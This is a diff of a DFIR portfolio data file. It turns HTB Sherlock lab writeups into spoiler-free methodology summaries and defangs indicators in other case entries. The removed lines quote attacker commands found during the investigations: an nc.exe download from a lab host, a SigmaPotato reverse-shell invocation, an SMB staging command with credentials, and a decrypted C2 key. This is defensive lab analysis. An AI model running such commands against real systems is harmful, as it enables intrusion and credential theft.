-        { tool: 'Node.js VM Deobfuscator + PyCryptodome', purpose: 'Extract Mythic AES-256-CBC PSK from core_nbag.js and decrypt WebSocket C2 traffic' },
-        { tool: 'tshark + Chainsaw + SQLite3', purpose: 'Correlate HTTP/WebSocket streams, Sysmon EID 1/11, and Chrome History artifacts' },
+        { tool: 'Python MDMP + .pdata Unwinder / objdump', purpose: 'Parse Crashpad minidump exception records, register states, and x64 call stacks without symbol servers' },
+        { tool: 'Offline JS AST/VM Analyzer + PyCryptodome', purpose: 'Audit obfuscated extension scripts and model symmetric WebSocket C2 payload framing' },
+        { tool: 'tshark + Chainsaw + SQLite3', purpose: 'Correlate HTTP/WebSocket streams, Sysmon EID 1/11, and browser history artifacts in UTC' },
       ],
     },
     glossary: [
-      { term: 'Crashpad Minidump (.dmp)', definition: 'Windows MDMP crash snapshot storing exception code (0xC0000005), thread registers, module list, and stack memory' },
-      { term: 'CVE-2026-2441', definition: 'Chromium Blink CSSFontFeatureValuesMap iterator invalidation / use-after-free fixed in Chrome 145.0.7632.75' },
-      { term: 'Native Messaging Host', definition: 'Chrome IPC bridge (stdio JSON) allowing a browser extension to execute an OS-level binary (util_bridge.exe)' },
-      { term: 'Mythic WebSocket C2', definition: 'Base64 envelope containing 36-byte UUID + 16-byte IV + AES-256-CBC ciphertext + 32-byte HMAC-SHA256' },
+      { term: 'Crashpad Minidump (.dmp)', definition: 'Windows MDMP crash snapshot storing exception code, thread registers, module list, and stack memory' },
+      { term: 'x64 .pdata Unwinding', definition: 'Exception directory table used to reconstruct native call stacks from raw minidump memory' },
+      { term: 'Native Messaging Host', definition: 'Browser IPC bridge allowing an extension to invoke a registered local OS executable over stdio JSON' },
     ],
     timeline: [
-      { time: '10:04:07.134', artefact: 'Chrome History SQLite', finding: 'Victim visited http://cdn-research.lab.ru:8000/web-exploitation.html triggering CVE-2026-2441' },
-      { time: '10:04:07.253', artefact: 'Sysmon EID 11 + Crashpad .dmp', finding: 'Access Violation 0xC0000005 in chrome!blink::String::operator=+0x18 (00007ffd925eb8d8 -> 00007ffd9d1bc0c0) via FontFeatureValuesMapIterationSource::FetchNextItem (00002b340040ec50)' },
-      { time: '10:04:22.223', artefact: 'Sysmon EID 11 (Zone.Identifier)', finding: 'Auto-downloaded malicious extension archive Course-Downloader.zip' },
-      { time: '10:05:04.349', artefact: 'PCAP Frame 67 (ws://192.168.1.12:8081)', finding: 'Extension mgalffcjmefjcdknieemjkkjdadillhh checked in over AES-256-CBC WebSocket C2' },
-      { time: '10:07:02.269', artefact: 'Sysmon EID 1 + invoice.bat + install.py', finding: 'Executed invoice.bat -> install.py registering Native Messaging Host util_bridge.exe (com.adobe.chrome.agent.json)' },
-      { time: '10:07:45.186', artefact: 'PCAP Frame 416 (Decrypted C2)', finding: 'dump_cookies exfiltrated payment_info cookie from web-exploitation.lab.ru containing Tony credit card JSON' },
+      { time: 'Phase 1', artefact: 'Browser History SQLite + Crashpad .dmp', finding: 'Mapped crash URL visit to renderer access violation and unwound faulting call stack in browser DLL' },
+      { time: 'Phase 2', artefact: 'Sysmon EID 11 + Zone.Identifier', finding: 'Tracked post-crash archive download and sideloaded Manifest V3 browser extension artifacts' },
+      { time: 'Phase 3', artefact: 'Sysmon EID 1 + Native Messaging Manifest', finding: 'Traced batch/script installer registering a local Native Messaging Host binary' },
+      { time: 'Phase 4', artefact: 'PCAP WebSocket Frames + Extension JS', finding: 'Modeled UUID + IV + AES-CBC + HMAC WebSocket envelope to analyze C2 tasking & cookie exfiltration' },
     ],
     iocs: [
-      'Crash URL: http://cdn-research.lab.ru:8000/web-exploitation.html (Chrome 144.0.7559.133 / CVE-2026-2441)',
-      'Faulting Module & VA: chrome.dll | RIP 00007ffd925eb8d8 (blink::String::operator=+0x18) -> Write AV 00007ffd9d1bc0c0',
-      'Iterator Object: 00002b340040ec50 (FontFeatureValuesMapIterationSource::FetchNextItem)',
-      'Extension & Native Host: Course-Downloader.zip | ID mgalffcjmefjcdknieemjkkjdadillhh | util_bridge.exe | chrome_agent.py',
-      'C2 Endpoint: ws://192.168.1.12:8081/socket | PSK RKO8QXxJUvBOIwdazffk0kuxaP0fU2QeDH1YGEUiVdo=',
-      'Archive SHA-256: a8c0bd1a9211df079dd00670f22905ee6f39e90274992a3a0fd387003ebd6e55',
+      'Spoiler-Free Notice: Specific HTB Sherlock URLs, extension IDs, memory addresses, PSKs, card details, and timestamps are withheld.',
+      'Key Artifact Classes: Crashpad .dmp · Chrome History SQLite · Sysmon EID 1/11 · Manifest V3 JS · WebSocket PCAP',
     ],
     recommendations: [
-      'Patch Chromium/Chrome browsers immediately to >= 145.0.7632.75 (or patched Extended Stable) to remediate CVE-2026-2441 (D3-SU).',
-      'Enforce Chrome Enterprise GPO ExtensionInstallBlocklist=*, DeveloperToolsAvailability=2, and NativeMessagingBlocklist=* to prevent sideloaded extensions and rogue native hosts (D3-EAL).',
-      'Eliminate plaintext storage of payment card details in browser cookies; enforce Secure, HttpOnly, and server-side tokenization (D3-DVE).',
+      'Maintain strict browser patching SLAs to remediate renderer memory-corruption vulnerabilities (D3-SU).',
+      'Enforce enterprise browser policies blocking unapproved extensions (ExtensionInstallBlocklist=*), developer mode, and Native Messaging Hosts (D3-EAL).',
+      'Never store sensitive payment or session data in client-accessible cookies; enforce Secure, HttpOnly, and server-side tokenization (D3-DVE).',
     ],
-    writeup: `### HTB Sherlock: Broken Tab (ID: 1966 — Medium) — 13/13 Tasks Verified
+    writeup: `### HTB Sherlock: Broken Tab — Spoiler-Free DFIR Methodology
 
-**Executive Summary**
-On \`2026-10-23 10:04:07 UTC\`, the victim visited \`http://cdn-research.lab.ru:8000/web-exploitation.html\` in Chrome \`144.0.7559.133\`, triggering a renderer access violation (\`0xC0000005\`) captured in Crashpad minidump \`099e48ce-0778-4b92-acb4-8754f2c18ba4.dmp\`.
+> **HTB Sherlock Policy:** To preserve challenge integrity, exact task answers, faulting memory offsets, extension IDs, encryption keys, URLs, timestamps, and exfiltrated record contents are omitted.
 
-**Crash Dump & x64 Stack Reconstruction (CVE-2026-2441)**
-- **Faulting Instruction:** \`chrome!blink::String::operator=+0x18\` at \`00007ffd925eb8d8\` (\`lock inc dword ptr [rax]\`) attempting to write to read-only \`.rdata\` address \`00007ffd9d1bc0c0\`.
-- **Call Stack & Object:** Invoked by \`FontFeatureValuesMapIterationSource::FetchNextItem\` (native iterator object at \`00002b340040ec50\`) via \`v8_sync_iterator_css_font_feature_values_map::NextOperationCallback\` (**CVE-2026-2441**).
-
-**Malicious Extension & Mythic C2 Decryption**
-- Auto-downloaded \`Course-Downloader.zip\` (\`mgalffcjmefjcdknieemjkkjdadillhh\`), connected to WebSocket C2 \`192.168.1.12:8081\`, and via \`invoice.bat\` -> \`install.py\` registered Native Messaging Host \`util_bridge.exe\`.
-- Extracted AES-256-CBC key \`RKO8QXxJUvBOIwdazffk0kuxaP0fU2QeDH1YGEUiVdo=\` from \`core_nbag.js\` and decrypted \`dump_cookies\` (Frame 416) revealing exfiltrated \`payment_info\`: \`{"name":"Tony","card":"3782 822463 10006","expiry":"10/27"}\`.`,
-    outcomeMetric: '13/13 tasks verified · CVE-2026-2441 minidump traced · Mythic WebSocket C2 decrypted',
+**Analytical Workflow**
+1. **Minidump & Stack Unwinding:** Parsed the Windows Crashpad \`.dmp\` exception record and module list, then walked \`.pdata\` unwind metadata to resolve the faulting browser renderer path.
+2. **Extension & Host Persistence:** Audited the Manifest V3 extension directory and correlated \`Sysmon EID 1/11\` events to locate the Native Messaging Host registration.
+3. **Encrypted C2 Framing:** Identified the WebSocket envelope layout (UUID header, IV, AES-CBC ciphertext, HMAC-SHA256) from static JavaScript inspection to map C2 commands against PCAP frames.`,
+    outcomeMetric: 'Spoiler-free methodology · Minidump unwinding + Extension + WebSocket C2 workflow',
     links: [
-      { kind: 'writeup', url: '/porto-BT/writeups/sherlock-broken-tab/WRITEUP_MASTER.md', label: 'Master Playbook' },
-      { kind: 'repo', url: '/porto-BT/writeups/sherlock-broken-tab/decrypt_mythic_ws.py', label: 'decrypt_mythic_ws.py' },
+      { kind: 'writeup', url: '/porto-BT/docs/sherlock-broken-tab/WRITEUP_MASTER/', label: 'Methodology Brief (Spoiler-Free)' },
     ],
   },
   {
     id: 'cf-sherlock-sasync',
-    codename: 'Sherlock: SaSync — MSSQL → Shadow Credentials → KCD & DCSync',
+    codename: 'Sherlock: SaSync — AD Lateral & Kerberos Delegation Methodology',
+    track: 'labs',
     domain: 'dfir',
+    domains: ['dfir'],
+    sourceLabel: 'HTB Sherlock · Spoiler-Free',
+    spoilerFree: true,
     date: '2026-12',
     summary:
-      'End-to-end Active Directory & network forensics (HTB Sherlock #1692, 17/17 tasks). Reconstructed MSSQL sa compromise & xp_cmdshell foothold, SigmaPotato SYSTEM escalation, SAM/SYSTEM/SECURITY SMB exfiltration, Shadow Credentials on websvc, Kerberos Constrained Delegation (S4U2Proxy) to DC2, PsExec lateral movement, and DCSync.',
-    role: 'Lead AD DFIR Investigator',
+      'Spoiler-free Active Directory & network forensics methodology walkthrough. Covers correlating MSSQL TDS command telemetry, potato privilege escalation, SMB hive staging, Shadow Credentials (msDS-KeyCredentialLink), Kerberos Constrained Delegation (S4U2Proxy), and DCSync EVTX/PCAP trails.',
+    role: 'DFIR Practitioner (Lab Exercise)',
     techniques: [
       { attackId: 'T1505.001', name: 'SQL Stored Procedures (xp_cmdshell)' },
       { attackId: 'T1098', name: 'Account Manipulation (Shadow Credentials)' },
@@ -549,61 +571,57 @@ On \`2026-10-23 10:04:07 UTC\`, the victim visited \`http://cdn-research.lab.ru:
     ],
     scope: {
       summary:
-        'Target: SOC L2/L3, Active Directory Incident Responders. Scope: SqlSvr and DC2 EVTX collections (Security, Application, System, PowerShell Operational, Directory Service), $MFT/$UsnJrnl, and shanocorp_traffic.pcapng across child domain DB-TEST.SHANOCORP.HTB. All findings cross-validated across host EVTX and network PCAP with clock-skew normalization (~2s delta).',
+        'Spoiler-Free Methodology Summary (HTB Sherlock Policy): Exact hostnames, IP addresses, service names, GUIDs, account names, filenames, hashes, and timestamps are withheld. Focuses on multi-host EVTX + PCAP clock-skew normalization and AD attack-path correlation.',
       tools: [
-        { tool: 'Chainsaw (dump --jsonl) + Python', purpose: 'Parse Security (4624/4625/4662/4688/4768/4769/4776), Application (18456), System (7045), and PowerShell (4104)' },
-        { tool: 'tshark / Wireshark', purpose: 'Dissect TDS xp_cmdshell batches, HTTP staging, LDAP msDS-KeyCredentialLink writes, Kerberos S4U2Self/S4U2Proxy, and DRSUAPI' },
+        { tool: 'Chainsaw (dump --jsonl) + Python', purpose: 'Correlate Security (4624/4625/4662/4688/4768/4769/4776), Application, System (7045), and PowerShell (4104) logs' },
+        { tool: 'tshark / Wireshark', purpose: 'Dissect TDS xp_cmdshell batches, HTTP tool staging, LDAP msDS-KeyCredentialLink writes, Kerberos S4U2Self/S4U2Proxy, and DRSUAPI' },
       ],
     },
     glossary: [
-      { term: 'Shadow Credentials', definition: 'Abuse of write permissions on msDS-KeyCredentialLink to inject an attacker certificate and authenticate via PKINIT (EID 4768 PreAuthType=16)' },
-      { term: 'Kerberos Constrained Delegation', definition: 'AD feature allowing a service with TRUSTED_TO_AUTH_FOR_DELEGATION + msDS-AllowedToDelegateTo to impersonate users via S4U2Self/S4U2Proxy' },
-      { term: 'DCSync (EID 4662)', definition: 'Abuse of DS-Replication-Get-Changes (1131f6aa) and Get-Changes-All (1131f6ad) via DRSUAPI to extract domain password hashes' },
+      { term: 'Shadow Credentials', definition: 'Abuse of write permissions on msDS-KeyCredentialLink to inject a certificate and authenticate via PKINIT (EID 4768 PreAuthType=16)' },
+      { term: 'Kerberos Constrained Delegation', definition: 'AD feature allowing delegation-enabled services to impersonate users via S4U2Self/S4U2Proxy' },
+      { term: 'DCSync (EID 4662)', definition: 'Abuse of DS-Replication-Get-Changes(-All) rights via DRSUAPI to extract domain credential hashes' },
     ],
     timeline: [
-      { time: '19:26:26', artefact: 'PCAP Frame 507–511', finding: 'Internal beachhead 192.168.186.135 initiated TCP SYN port scan against SqlSvr (192.168.186.139)' },
-      { time: '19:27:24', artefact: 'PCAP TDS Frame 3936 + SqlSvr 4688', finding: 'First remote command via MSSQL xp_cmdshell (dir C:\\) spawned by sqlservr.exe' },
-      { time: '19:27:59', artefact: 'PCAP Frame 4130–4135', finding: 'Downloaded http://192.168.186.135:9999/nc.exe and established interactive shell on port 4444' },
-      { time: '19:28:35', artefact: 'SqlSvr Security 4688 + PS 4104', finding: '.\\SigmaPotato.exe --revshell 192.168.186.135 5555 -> SYSTEM; dumped SAM/SYSTEM/SECURITY and staged via net use n: \\\\192.168.186.135\\DevMachine' },
-      { time: '19:31:01', artefact: 'DC2 Security 4776 / 4624', finding: 'Credential stuffing succeeded against DB-TEST\\rumen.katincharov from 192.168.186.135' },
-      { time: '19:32:03', artefact: 'PCAP LDAP Frame 21313 + DC2 4768', finding: 'Wrote msDS-KeyCredentialLink on DB-TEST.SHANOCORP.HTB\\websvc and obtained PKINIT TGT without password' },
-      { time: '19:36:57', artefact: 'DC2 4624 + System 7045', finding: 'S4U2Proxy impersonated Administrator (GUID c95ca50a-461f-771a-5f05-918141638369); PsExec service vpHM (%systemroot%\\FyPDJNvh.exe) granted SYSTEM on DC2' },
-      { time: '19:39:50', artefact: 'DC2 Security 4662 + PS 4104', finding: 'DCSync executed via mimikatz.exe (DS-Replication-Get-Changes-All), followed by Get-ADTrust -Filter * at 19:40:44' },
+      { time: 'Phase 1', artefact: 'PCAP TDS + Application/Security EVTX', finding: 'Identified initial database service abuse and child command execution spawned via SQL stored procedures' },
+      { time: 'Phase 2', artefact: 'Security EID 4688 + PowerShell 4104', finding: 'Traced local privilege escalation and registry hive staging over SMB' },
+      { time: 'Phase 3', artefact: 'PCAP LDAP + DC Security EID 4768', finding: 'Correlated msDS-KeyCredentialLink attribute modification with anomalous PKINIT TGT acquisition' },
+      { time: 'Phase 4', artefact: 'Security EID 4624/4662 + System 7045', finding: 'Reconstructed S4U2Proxy impersonation, remote service execution, and DRSUAPI replication telemetry' },
     ],
     iocs: [
-      'Beachhead IP: 192.168.186.135 (Workstation dev01 · HTTP :9999 · RevShell :4444/:5555 · SMB DevMachine)',
-      'Compromised Accounts: MSSQL sa | DB-TEST\\rumen.katincharov | DB-TEST.SHANOCORP.HTB\\websvc | Administrator',
-      'Escalated Logon GUID: c95ca50a-461f-771a-5f05-918141638369 (TransmittedServices: websvc@DB-TEST.SHANOCORP.HTB)',
-      'Tools & Services: C:\\Temp\\nc.exe | C:\\Temp\\SigmaPotato.exe | C:\\Temp\\mimikatz.exe | Service vpHM (%systemroot%\\FyPDJNvh.exe)',
-      'Archive SHA-256: 5a5dabf8d4653134656e69aea2a1b531bad24e0ddcbdbd92b0bd251c3403ae24',
+      'Spoiler-Free Notice: Specific HTB Sherlock domain names, accounts, IPs, GUIDs, service names, and timestamps are withheld.',
+      'Key Telemetry Pairs: MSSQL TDS + EID 4688 · LDAP msDS-KeyCredentialLink + EID 4768 (PreAuthType=16) · S4U2Proxy + EID 4662',
     ],
     recommendations: [
-      'Disable xp_cmdshell, disable/rename the MSSQL sa login, and restrict TCP/1433 firewall rules to authorized application tiers (D3-SPP).',
-      'Enable SACL auditing (EID 5136) on msDS-KeyCredentialLink and alert on unexpected PKINIT (EID 4768 PreAuthType=16) logons for service accounts (D3-DA).',
-      'Audit and remove unnecessary TRUSTED_TO_AUTH_FOR_DELEGATION flags; place privileged accounts in Protected Users and mark them sensitive/non-delegable (D3-UAP).',
-      'Monitor EID 4662 for DS-Replication-Get-Changes(-All) from non-replicated contexts and restrict replication ACLs on domain root objects (D3-AL).',
+      'Disable xp_cmdshell, disable/rename built-in sa accounts, and restrict SQL ports to authorized application tiers (D3-SPP).',
+      'Enable SACL auditing (EID 5136) on msDS-KeyCredentialLink and alert on unexpected PKINIT (EID 4768 PreAuthType=16) logons (D3-DA).',
+      'Audit TRUSTED_TO_AUTH_FOR_DELEGATION flags, place privileged accounts in Protected Users, and monitor EID 4662 replication requests (D3-UAP / D3-AL).',
     ],
-    writeup: `### HTB Sherlock: SaSync (ID: 1692 — Medium) — 17/17 Tasks Verified
+    writeup: `### HTB Sherlock: SaSync — Spoiler-Free DFIR Methodology
 
-**Executive Summary**
-Reconstructed a full child-domain compromise in \`DB-TEST.SHANOCORP.HTB\` originating from internal developer beachhead \`192.168.186.135\` starting at \`2026-03-09 19:26:26 UTC\`.
+> **HTB Sherlock Policy:** To preserve challenge integrity, exact task answers, hostnames, accounts, IPs, GUIDs, service names, hashes, and timestamps are omitted.
 
-**Attack Chain Reconstructed (PCAP + SqlSvr/DC2 EVTX)**
-- **Initial Access & Escalation:** MSSQL brute force -> \`xp_cmdshell\` via \`sqlservr.exe\` (\`19:27:24 UTC\`) -> \`http://192.168.186.135:9999/nc.exe\` interactive shell (\`19:27:59 UTC\`) -> \`.\\SigmaPotato.exe --revshell 192.168.186.135 5555\` -> SMB hive exfil via \`net use n: \\\\192.168.186.135\\DevMachine /user:dev01 dev01\`.
-- **AD Escalation & Domain Compromise:** Credential stuffing compromised \`DB-TEST\\rumen.katincharov\` (\`19:31:01 UTC\`) -> LDAP write to \`msDS-KeyCredentialLink\` on \`DB-TEST.SHANOCORP.HTB\\websvc\` -> **Kerberos constrained delegation, S4U2Proxy** impersonating \`Administrator\` (Logon GUID \`c95ca50a-461f-771a-5f05-918141638369\`) -> PsExec service \`vpHM\` on \`DC2\` (\`19:36:57 UTC\`) -> \`mimikatz.exe\` DCSync \`EID 4662\` (\`19:39:50 UTC\`) -> \`Get-ADTrust -Filter *\`.`,
-    outcomeMetric: '17/17 tasks verified · Full MSSQL → Shadow Credentials → S4U2Proxy → DCSync timeline',
+**Analytical Workflow**
+1. **Clock-Skew Normalization:** Aligned network PCAP frames with database server and domain controller EVTX logs before building the unified UTC timeline.
+2. **Foothold & Escalation Correlation:** Paired TDS command batches in PCAP with \`Security EID 4688\` process creation and SMB staging traffic.
+3. **AD Delegation & Replication Audit:** Correlated LDAP \`msDS-KeyCredentialLink\` writes with \`EID 4768\` PKINIT logons, \`S4U2Proxy\` service tickets, \`System EID 7045\`, and \`EID 4662\` DRSUAPI replication events.`,
+    outcomeMetric: 'Spoiler-free methodology · Multi-host EVTX + PCAP AD attack-chain blueprint',
     links: [
-      { kind: 'writeup', url: '/porto-BT/writeups/sherlock-sasync/WRITEUP_MASTER.md', label: 'Master Playbook' },
+      { kind: 'writeup', url: '/porto-BT/docs/sherlock-sasync/WRITEUP_MASTER/', label: 'Methodology Brief (Spoiler-Free)' },
     ],
   },
   {
     id: 'cf-xloader-invoice-2026',
     codename: 'Case: Invoice Phishing → Fileless XLoader',
+    track: 'research',
     domain: 'malware',
+    domains: ['malware', 'dfir', 'detection'],
+    sourceLabel: 'Threat Research',
+    featured: true,
     date: '2026-12',
     summary:
       'End-to-end DFIR & malware RE of a multi-stage invoice phishing campaign delivering fileless XLoader (v7.5+/v8.x). Unpacked 4 stages (RAR5 → VBScript → AES-256-CBC PowerShell → reflective .NET hollowing into aspnet_compiler.exe), extracted 1 primary C2 vs 64 decoys via xrc4/20-byte key derivation, and proved broken HKCU\\Run persistence across 2-pass air-gapped dynamic runs.',
-    role: 'Lead DFIR & Malware Analyst',
+    role: 'DFIR & Malware Researcher',
     techniques: [
       { attackId: 'T1566.001', name: 'Phishing: Spearphishing Attachment' },
       { attackId: 'T1055.012', name: 'Process Hollowing (aspnet_compiler.exe)' },
@@ -656,18 +674,22 @@ End-to-end DFIR and malware reverse engineering of an invoice-themed phishing at
     outcomeMetric: '4 stages unpacked · 1 primary C2 + 64 decoys extracted · 13 Sigma + 6 YARA rules validated',
     links: [
       { kind: 'repo', url: 'https://github.com/pepbritisnasetiawan/case-xloader-invoice-campaign', label: 'GitHub Repo (Full Case)' },
-      { kind: 'writeup', url: '/porto-BT/writeups/xloader-invoice-2026/02_TECHNICAL_REPORT.md', label: 'Technical Report (36KB)' },
-      { kind: 'writeup', url: '/porto-BT/writeups/xloader-invoice-2026/04_DETECTION_PACK.md', label: 'Detection Pack' },
+      { kind: 'writeup', url: '/porto-BT/docs/xloader-invoice-2026/02_TECHNICAL_REPORT/', label: 'Technical Report (36KB)' },
+      { kind: 'writeup', url: '/porto-BT/docs/xloader-invoice-2026/04_DETECTION_PACK/', label: 'Detection Pack' },
       { kind: 'repo', url: '/porto-BT/writeups/xloader-invoice-2026/extract_xloader_config.py', label: 'extract_xloader_config.py' },
     ],
   },
   {
     id: 'cf-email-triage-lspp',
     codename: 'SOC Triage: LSPP Surveillance Email (DKIM/SPF & TinyURL)',
-    domain: 'dfir',
+    track: 'research',
+    domain: 'soc',
+    domains: ['soc', 'dfir'],
+    sourceLabel: 'SOC Triage',
+    featured: true,
     date: '2026-10',
     summary:
-      'Forensic email triage (IR-20261001-LSPP-01) of a suspected phishing blast carrying a public TinyURL shortener and WhatsApp bot instruction. Extracted raw MAPI transport headers from .msg/.eml exhibits, verified valid DKIM (aliyun-ap-southeast-1) and SPF alignment from Alibaba Cloud DirectMail (8.219.25.224), and classified as Benign Vendor Blast Anomaly.',
+      'Forensic email triage (IR-20261001-LSPP-01) of a suspected phishing blast carrying a public TinyURL shortener and WhatsApp bot instruction. Extracted raw MAPI transport headers from .msg/.eml exhibits, verified valid DKIM (aliyun-ap-southeast-1) and SPF alignment from Alibaba Cloud DirectMail (8[.]219[.]25[.]224), and classified as Benign Vendor Blast Anomaly.',
     role: 'SOC Tier 3 / Email Forensics',
     techniques: [
       { attackId: 'T1566.002', name: 'Phishing: Spearphishing Link (Suspected / Cleared)' },
@@ -682,12 +704,12 @@ End-to-end DFIR and malware reverse engineering of an invoice-themed phishing at
       ],
     },
     timeline: [
-      { time: '11:11 UTC', artefact: 'Raw MAPI Transport Header (.msg)', finding: 'External email from LSP LSPP <lspp@mail2.lspp.or.id> passed SPF & DKIM via 8.219.25.224 (Alibaba Cloud DirectMail SG)' },
-      { time: 'Triage', artefact: 'Body & URL Inspection', finding: 'Flagged for public TinyURL (tinyurl.com/7fppedbn) and WhatsApp submission workflow; classified Benign Vendor Blast Anomaly (Low Severity Hygiene Risk)' },
+      { time: '11:11 UTC', artefact: 'Raw MAPI Transport Header (.msg)', finding: 'External email from LSP LSPP <lspp@mail2[.]lspp[.]or[.]id> passed SPF & DKIM via 8[.]219[.]25[.]224 (Alibaba Cloud DirectMail SG)' },
+      { time: 'Triage', artefact: 'Body & URL Inspection', finding: 'Flagged for public TinyURL (tinyurl[.]com/7fppedbn) and WhatsApp submission workflow; classified Benign Vendor Blast Anomaly (Low Severity Hygiene Risk)' },
     ],
     iocs: [
-      'Sender Header: LSP LSPP <lspp@mail2.lspp.or.id> (DKIM selector: aliyun-ap-southeast-1 · PASS)',
-      'Relay IP: 8.219.25.224 (Alibaba Cloud DirectMail Singapore · SPF PASS)',
+      'Sender Header: LSP LSPP <lspp@mail2[.]lspp[.]or[.]id> (DKIM selector: aliyun-ap-southeast-1 · PASS)',
+      'Relay IP: 8[.]219[.]25[.]224 (Alibaba Cloud DirectMail Singapore · SPF PASS)',
       'Operational Hygiene Risk Artifacts: tinyurl[.]com/7fppedbn · WhatsApp bot submission channel',
     ],
     recommendations: [
@@ -697,23 +719,26 @@ End-to-end DFIR and malware reverse engineering of an invoice-themed phishing at
     writeup: `### IR-20261001-LSPP-01 — Email Security & Spoofing Triage
 
 **Executive Summary**
-An external email (*"Surveilan Oktober-Desember 2026"*) from \`LSP LSPP <lspp@mail2.lspp.or.id>\` was escalated to the SOC due to a public URL shortener (\`tinyurl.com/7fppedbn\`) and instructions to submit certification data via WhatsApp.
+An external email (original Indonesian subject: *"Surveilan Oktober-Desember 2026"*) from \`LSP LSPP <lspp@mail2[.]lspp[.]or[.]id>\` was escalated to the SOC due to a public URL shortener (\`tinyurl[.]com/7fppedbn\`) and instructions to submit certification data via WhatsApp.
 
 **Forensic Verification**
-- **Cryptographic Authentication:** Raw MAPI transport headers (\`.msg\`) confirmed a valid DKIM signature (\`aliyun-ap-southeast-1\`) and SPF pass from Alibaba Cloud DirectMail Singapore (\`8.219.25.224\`).
+- **Cryptographic Authentication:** Raw MAPI transport headers (\`.msg\`) confirmed a valid DKIM signature (\`aliyun-ap-southeast-1\`) and SPF pass from Alibaba Cloud DirectMail Singapore (\`8[.]219[.]25[.]224\`).
 - **Classification:** **Benign / False Positive Phishing (Vendor Blast Anomaly)** — High Confidence, Severity **Low** (Operational Hygiene Risk), pending out-of-band confirmation with the certifying body.`,
     outcomeMetric: 'DKIM/SPF verified · False positive phishing cleared · Cyber hygiene advisory issued',
     links: [
-      { kind: 'writeup', url: '/porto-BT/writeups/lspp-email-triage/INCIDENT_TRIAGE_REPORT.md', label: 'Full Triage Report (8KB)' },
+      { kind: 'writeup', url: '/porto-BT/docs/lspp-email-triage/INCIDENT_TRIAGE_REPORT/', label: 'Full Triage Report (8KB)' },
     ],
   },
   {
     id: 'cf-op-phantom-com',
     codename: 'Operation Phantom COM — .NET COM Interop & Killswitch RE',
+    track: 'research',
     domain: 'malware',
+    domains: ['malware'],
+    sourceLabel: 'Malware Research',
     date: '2026-08',
     summary:
-      'Static disassembly and COM/.NET interop analysis of a hybrid native-managed implant. Identified ole32.dll COM initialization, instantiated payload GUID dabcd999-1234-4567-89ab-1234567890ff via COM Interop, extracted key-generation constants (7, 42h), vtable dispatch opcodes (FF 50 58 / 60 / 68), and killswitch domain k1v7-echosim.net.',
+      'Static disassembly and COM/.NET interop analysis of a hybrid native-managed implant. Identified ole32.dll COM initialization, instantiated payload GUID dabcd999-1234-4567-89ab-1234567890ff via COM Interop, extracted key-generation constants (7, 42h), vtable dispatch opcodes (FF 50 58 / 60 / 68), and killswitch domain k1v7-echosim[.]net.',
     role: 'Malware Reverse Engineer',
     techniques: [
       { attackId: 'T1559.001', name: 'Inter-Process Communication: Component Object Model' },
@@ -742,74 +767,77 @@ An external email (*"Surveilan Oktober-Desember 2026"*) from \`LSP LSPP <lspp@ma
 **Key Findings (10/10 Investigated Artifacts)**
 - **COM Initialization & Bridge:** \`ole32.dll\` initializes the COM library on the main thread, bridging unmanaged native code and managed .NET classes via **COM Interop** with target GUID \`dabcd999-1234-4567-89ab-1234567890ff\`.
 - **Vtable Dispatch Opcodes:** Managed entry (\`FF 50 68\`), decryption routine (\`FF 50 58\`), and decrypted payload execution (\`FF 50 60\`).
-- **Crypto & Network Indicators:** Key-generation constants \`7\` and \`42h\`; killswitch resolution via \`getaddrinfo\` targeting \`k1v7-echosim.net\`; lateral share enumeration via \`NetShareEnum\`.`,
+- **Crypto & Network Indicators:** Key-generation constants \`7\` and \`42h\`; killswitch resolution via \`getaddrinfo\` targeting \`k1v7-echosim[.]net\`; lateral share enumeration via \`NetShareEnum\`.`,
     outcomeMetric: '10/10 RE objectives solved · COM GUID, vtable opcodes & killswitch extracted',
     links: [
-      { kind: 'writeup', url: '/porto-BT/writeups/op-phantom-com/WRITEUP.md', label: 'Full Analysis Notes' },
+      { kind: 'writeup', url: '/porto-BT/docs/op-phantom-com/WRITEUP/', label: 'Full Analysis Notes' },
     ],
   },
   {
     id: 'cf-sherlock-mistic',
-    codename: 'Sherlock: Mistic — Quick Assist → RMM & DLL Sideloading',
+    codename: 'Sherlock: Mistic — RMM Social Engineering & DLL Sideloading Methodology',
+    track: 'labs',
     domain: 'dfir',
+    domains: ['dfir', 'malware'],
+    sourceLabel: 'HTB Sherlock · Spoiler-Free',
+    spoilerFree: true,
     date: '2026-07',
     summary:
-      'Hard-tier Windows 11 KAPE DFIR investigation (HTB Sherlock #1960, 17/17 tasks). Reconstructed social engineering via Microsoft Quick Assist (l9lk8r), unattended Remote Utilities RMM persistence (RManService), Windows Defender exclusions, DLL sideloading via signed mpextms.exe loading EndpointDlp.dll, PowerShell staging (3gh4tn4.zip), and LaZagne CREDHIST theft.',
-    role: 'Lead DFIR Investigator',
+      'Spoiler-free Windows 11 KAPE DFIR methodology walkthrough. Covers tracing remote-support social engineering via browser history, RMM service installation & host reconnection logs, Defender exclusion tampering, signed-binary DLL sideloading, and DPAPI credential theft artifacts.',
+    role: 'DFIR Practitioner (Lab Exercise)',
     techniques: [
-      { attackId: 'T1219', name: 'Remote Access Software (Quick Assist & Remote Utilities)' },
-      { attackId: 'T1574.002', name: 'Hijack Execution Flow: DLL Side-Loading (mpextms.exe)' },
+      { attackId: 'T1219', name: 'Remote Access Software (Remote Support & RMM Persistence)' },
+      { attackId: 'T1574.002', name: 'Hijack Execution Flow: DLL Side-Loading' },
       { attackId: 'T1562.001', name: 'Impair Defenses: Disable or Modify Tools' },
-      { attackId: 'T1555', name: 'Credentials from Password Stores (LaZagne / CREDHIST)' },
+      { attackId: 'T1555', name: 'Credentials from Password Stores (DPAPI / CREDHIST)' },
     ],
     scope: {
       summary:
-        'Target: SOC L2/L3 & Windows Incident Responders. Scope: Windows 11 x64 Build 26200 KAPE triage (host GIGA, user J0hnS) covering EVTX, Registry hives, $MFT/$UsnJrnl, Defender MPLog/MpWppTracing, Browser History, and Remote Utilities logs. All timestamps normalized to UTC.',
+        'Spoiler-Free Methodology Summary (HTB Sherlock Policy): Hostnames, usernames, remote session codes, attacker IPs, service names, filenames, hashes, and timestamps are withheld. Focuses on Windows 11 KAPE triage correlation across EVTX, Defender logs, Registry, and $MFT/$UsnJrnl.',
       tools: [
-        { tool: 'KAPE + Chainsaw + Python EVTX/Registry', purpose: 'Correlate System (7045/1074), Defender Operational, PowerShell (4104), and Remote Utilities Security hashes' },
-        { tool: 'SQLite3 + MPLog / MpWppTracing parsers', purpose: 'Reconstruct Bing/Reddit lure, Quick Assist session l9lk8r, and mpextms.exe -> EndpointDlp.dll sideloading' },
